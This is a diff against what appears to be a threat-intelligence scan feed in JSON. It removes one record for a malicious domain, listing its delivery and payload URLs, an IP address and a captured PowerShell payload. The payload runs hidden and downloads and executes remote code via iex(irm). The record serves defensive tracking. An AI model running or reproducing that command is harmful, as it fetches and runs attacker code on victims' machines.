@@ -5154,25 +5154,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmx4dhv9e0g7q0omlakefaou1",
     "ScannedAt": "2026-12-01T07:26:00.392000+00:00"
-  },
-  {
-    "UrlDomain": "papatty.ir",
-    "DeliveryUrl": [
-      "script.google.com",
-      "codes-veri.beer",
-      "softify.lat"
-    ],
-    "PayloadUrl": [
-      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
-      "https://softify.lat/w/8ecec3ba"
-    ],
-    "IP": [
-      "171.22.25.49"
-    ],
-    "Related": [],
-    "Payload": "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmx4cmw0z0g5h0oml1lsv1muw",
-    "ScannedAt": "2026-12-01T07:01:55.040000+00:00"
   }
 ]
